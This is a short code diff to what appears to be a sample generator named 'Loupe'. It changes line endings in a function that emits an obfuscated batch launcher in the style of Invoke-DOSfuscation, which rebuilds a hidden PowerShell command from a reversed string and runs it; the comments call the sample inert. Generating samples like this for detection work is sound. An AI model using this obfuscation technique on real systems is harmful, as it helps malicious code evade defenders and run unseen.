@@ -272,11 +272,11 @@ def cmd_dosfuscation_bat() -> str:
     cmd = 'powershell -nop -w hidden -c ' + ps
     rev = cmd[::-1]
     n = len(rev)
-    return ('@echo off\r\n'
-            'rem Loupe example: inert, the host is on the reserved .invalid domain.\r\n'
-            'rem Invoke-DOSfuscation\'s reversed shape: the command, backwards, read a character\r\n'
-            'rem at a time with delayed expansion; the PowerShell it starts reorders its pieces.\r\n'
-            '^c^m%COMSPEC:~-5,1% /V:ON /C "set R=' + rev + '&& f^or /L %%i in (' + str(n - 1) + ',-1,0) do set Q=!Q!!R:~%%i,1!&& if %%i==0 c^all %%Q:~3%%"\r\n')
+    return ('@echo off\n'
+            'rem Loupe example: inert, the host is on the reserved .invalid domain.\n'
+            'rem Invoke-DOSfuscation\'s reversed shape: the command, backwards, read a character\n'
+            'rem at a time with delayed expansion; the PowerShell it starts reorders its pieces.\n'
+            '^c^m%COMSPEC:~-5,1% /V:ON /C "set R=' + rev + '&& f^or /L %%i in (' + str(n - 1) + ',-1,0) do set Q=!Q!!R:~%%i,1!&& if %%i==0 c^all %%Q:~3%%"\n')
 
 
 def ps_dropper_zip() -> bytes:
